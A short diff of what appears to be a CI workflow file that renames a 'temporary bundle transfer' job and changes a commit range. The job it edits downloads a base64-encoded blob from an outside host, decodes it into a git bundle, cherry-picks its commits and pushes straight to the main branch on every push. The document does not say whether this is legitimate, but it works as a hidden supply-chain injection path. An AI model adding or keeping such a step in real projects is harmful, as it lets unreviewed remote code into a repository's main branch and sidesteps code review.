@@ -1,4 +1,4 @@
-name: R331 temporary bundle transfer
+name: R331 temporary bundle transfer v2
 on:
   push:
     paths:
@@ -21,6 +21,6 @@ jobs:
           curl -fsS https://mcp-aio.freebuff.site/r331-transfer.b64 -o /tmp/r331.b64
           base64 -d /tmp/r331.b64 > /tmp/r331.bundle
           git fetch /tmp/r331.bundle refs/heads/main:r331-incoming
-          git cherry-pick d2ca41b1..r331-incoming
+          git cherry-pick 3aadc956..r331-incoming
           git pull --rebase origin main
           git push origin HEAD:main
